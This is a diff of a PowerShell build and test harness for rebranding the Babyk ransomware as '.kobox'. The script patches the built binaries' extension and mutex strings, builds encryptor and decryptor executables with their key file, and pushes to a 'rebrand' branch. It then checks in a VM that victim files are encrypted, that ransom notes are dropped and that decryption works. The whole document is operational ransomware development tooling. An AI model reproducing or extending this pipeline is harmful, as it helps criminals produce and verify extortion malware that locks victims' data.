@@ -8,8 +8,8 @@ param(
 )
 $ErrorActionPreference = 'Stop'
 $R = $PSScriptRoot
-$B = Join-Path $PSScriptRoot 'builds\test'
-$I = 'C:\Ransomwares\dev\identity.txt'
+$KOB_B = Join-Path $PSScriptRoot 'builds\test'
+$KOB_I = 'C:\Ransomwares\dev\identity.txt'
 
 $utf8 = New-Object Text.UTF8Encoding $false
 
@@ -95,8 +95,8 @@ if ($Stage -eq 'build') {
   }
   $wPepe  = [Text.Encoding]::Unicode.GetBytes('.kobox')
   $wBabyk = [Text.Encoding]::Unicode.GetBytes('.babyk')
-  $aMut   = [Text.Encoding]::ASCII.GetBytes((Get-Content $I)[0])
-  $aSvc   = [Text.Encoding]::Unicode.GetBytes((Get-Content $I)[1])
+  $aMut   = [Text.Encoding]::ASCII.GetBytes((Get-Content $KOB_I)[0])
+  $aSvc   = [Text.Encoding]::Unicode.GetBytes((Get-Content $KOB_I)[1])
   $aOld   = [Text.Encoding]::ASCII.GetBytes('HaveSexWith')
   function Sect($bb,$nm){
     $ds=[BitConverter]::ToInt32($bb,0x3C); $ns=[BitConverter]::ToUInt16($bb,$ds+6); $so=[BitConverter]::ToUInt16($bb,$ds+20)
@@ -121,15 +121,15 @@ if ($Stage -eq 'build') {
   git -C $R push origin rebrand
   Write-Host 'pushed' -ForegroundColor Green
 
-  if (Test-Path $B) { Remove-Item $B -Recurse -Force }
+  if (Test-Path $KOB_B) { Remove-Item $KOB_B -Recurse -Force }
   Push-Location "$R\windows\builder"
-  "`r`n" | &  '.\x64\Release\builder.exe' $B
+  "`r`n" | &  '.\x64\Release\builder.exe' $KOB_B
   Pop-Location
-  foreach ($f in @("$B\e_win.exe","$B\d_win.exe","$B\ks.curve25519")) {
+  foreach ($f in @("$KOB_B\e_win.exe","$KOB_B\d_win.exe","$KOB_B\ks.curve25519")) {
     if (-not (Test-Path $f)) { throw "builder produced no $f" }
   }
   Write-Host ''
-  Write-Host "artifacts ready: $B" -ForegroundColor Cyan
+  Write-Host "artifacts ready: $KOB_B" -ForegroundColor Cyan
   Write-Host 'snapshot the VM, copy that folder in as C:\test-build, run -Stage run there' -ForegroundColor Cyan
   return
 }
@@ -180,7 +180,7 @@ foreach ($k in $man.Keys) {
 foreach ($dir in @($Target,"$Target\sub")) { if (-not (Test-Path (Join-Path $dir 'SECURITY_NOTICE.txt'))) { Write-Host "HARD: no note in $dir"; $bad++ } }
 
 Write-Host '== decrypt, click OK twice ==' -ForegroundColor Yellow
-for ($w=0; $w -lt 60; $w++) { try { $mm=[System.Threading.Mutex]::OpenExisting((Get-Content $I)[0]); $mm.Dispose(); Start-Sleep -Milliseconds 500 } catch { break } }; $pD = Start-Process -FilePath $DX -ArgumentList "-paths=$Target" -Wait -PassThru; $LASTEXITCODE = $pD.ExitCode
+for ($w=0; $w -lt 60; $w++) { try { $mm=[System.Threading.Mutex]::OpenExisting((Get-Content $KOB_I)[0]); $mm.Dispose(); Start-Sleep -Milliseconds 500 } catch { break } }; $pD = Start-Process -FilePath $DX -ArgumentList "-paths=$Target" -Wait -PassThru; $LASTEXITCODE = $pD.ExitCode
 $prev = -1; for ($w = 0; $w -lt 120; $w++) { Start-Sleep 1; if ((Get-ChildItem $Target -Recurse -File -Filter *.kobox*).Count -eq 0) { break } }
 
 foreach ($k in $man.Keys) {
@@ -238,7 +238,7 @@ foreach ($k in $man.Keys) {
 foreach ($dir in @($Target,"$Target\sub")) { if (-not (Test-Path (Join-Path $dir 'SECURITY_NOTICE.txt'))) { Write-Host "HARD: no note in $dir"; $bad++ } }
 
 Write-Host '== decrypt, click OK twice ==' -ForegroundColor Yellow
-for ($w=0; $w -lt 60; $w++) { try { $mm=[System.Threading.Mutex]::OpenExisting((Get-Content $I)[0]); $mm.Dispose(); Start-Sleep -Milliseconds 500 } catch { break } }; $pD = Start-Process -FilePath $DX -ArgumentList "-paths=$Target" -Wait -PassThru; $LASTEXITCODE = $pD.ExitCode
+for ($w=0; $w -lt 60; $w++) { try { $mm=[System.Threading.Mutex]::OpenExisting((Get-Content $KOB_I)[0]); $mm.Dispose(); Start-Sleep -Milliseconds 500 } catch { break } }; $pD = Start-Process -FilePath $DX -ArgumentList "-paths=$Target" -Wait -PassThru; $LASTEXITCODE = $pD.ExitCode
 $prev = -1; for ($w = 0; $w -lt 120; $w++) { Start-Sleep 1; if ((Get-ChildItem $Target -Recurse -File -Filter *.kobox*).Count -eq 0) { break } }
 
 foreach ($k in $man.Keys) {
